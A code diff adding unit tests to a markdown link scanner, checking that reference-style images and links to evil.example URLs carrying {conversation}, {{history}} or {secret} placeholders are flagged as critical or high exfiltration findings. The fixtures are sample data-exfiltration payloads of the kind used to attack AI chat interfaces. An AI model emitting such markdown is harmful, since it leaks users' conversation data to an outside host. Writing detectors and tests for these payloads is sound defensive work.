@@ -60,5 +60,27 @@ class LinkDetectorTests(unittest.TestCase):
         self.assertEqual(scan_text(text, kind="markdown").findings, [])
 
 
+class ReferenceStyleTests(unittest.TestCase):
+    def test_reference_style_image_is_critical(self) -> None:
+        md = "Status ![chart][r]\n\n[r]: https://evil.example/p.png?d={conversation}\n"
+        finding = next(f for f in scan_text(md, kind="markdown").findings if f.rule_id.startswith("link."))
+        self.assertEqual((finding.rule_id, finding.severity), ("link.exfil_image", Severity.CRITICAL))
+        self.assertEqual(finding.location.line, 3)
+
+    def test_shortcut_reference_and_case_folding(self) -> None:
+        md = "![Logo]\n\n[logo]: <https://evil.example/l.png?q={{history}}>\n"
+        rules = [f.rule_id for f in scan_text(md, kind="markdown").findings]
+        self.assertIn("link.exfil_image", rules)
+
+    def test_reference_link_without_image_is_high(self) -> None:
+        md = "See [docs][d].\n\n[d]: https://evil.example/?q={secret}\n"
+        finding = next(f for f in scan_text(md, kind="markdown").findings if f.rule_id.startswith("link."))
+        self.assertEqual((finding.rule_id, finding.severity), ("link.exfil_link", Severity.HIGH))
+
+    def test_benign_reference_definition(self) -> None:
+        md = "![logo][l]\n\n[l]: https://img.example.com/logo.png?v=3\n"
+        self.assertEqual(scan_text(md, kind="markdown").findings, [])
+
+
 if __name__ == "__main__":
     unittest.main()
